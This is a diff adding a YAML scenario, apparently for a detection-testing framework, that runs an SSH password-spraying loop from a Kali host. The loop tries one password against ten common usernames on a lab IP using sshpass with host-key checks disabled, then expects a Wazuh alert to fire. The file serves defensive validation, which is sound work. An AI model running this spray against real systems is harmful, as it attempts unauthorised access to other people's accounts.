@@ -1,0 +1,13 @@
+# Pulvérisation : un mot de passe sur une dizaine de comptes (souvent inexistants).
+id: X7
+name: Pulvérisation de mots de passe SSH
+techniques: [T1110.003]
+steps:
+  - on: kali
+    timeout: 300
+    run: >-
+      for u in admin oracle deploy test postgres ubuntu git ftp backup jenkins; do
+      sshpass -p 'Printemps2026!' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+      -o PreferredAuthentications=password -o ConnectTimeout=5 "$u@192.168.10.20" true; done; true
+expected:
+  - { name: Wazuh 100113 pulvérisation, source: wazuh, search: "index=hids_wazuh rule_id=100113", min_count: 1 }
